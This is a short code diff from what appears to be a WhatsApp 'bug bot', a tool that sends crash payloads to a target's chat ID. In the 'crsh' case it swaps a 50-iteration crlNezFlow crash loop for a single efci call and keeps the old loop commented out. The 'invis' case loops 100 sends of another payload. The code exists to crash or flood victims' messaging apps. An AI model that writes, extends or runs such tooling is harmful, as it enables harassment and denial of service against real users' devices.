@@ -21,11 +21,15 @@ async function sendBugPayload(sock, bug, targetJid) {
       await bugs.sendHai(sock, targetJid);
       break;
     case "crsh":
-      for (let i = 0; i < 50; i++) {
-        await bugs.crlNezFlow(sock, targetJid);
-        await sleep(100);
-      }
-    break;
+      // [SEMENTARA] Pakai efci; kembalikan ke crlNezFlow (50x loop) untuk versi asli.
+      await bugs.efci(sock, targetJid);
+      break;
+    // Versi asli crsh:
+    // for (let i = 0; i < 50; i++) {
+    //   await bugs.crlNezFlow(sock, targetJid);
+    //   await sleep(100);
+    // }
+    // break;
     case "invis":
       for (let i = 0; i < 100; i++) {
         await bugs.hu2n7sh(sock, targetJid);
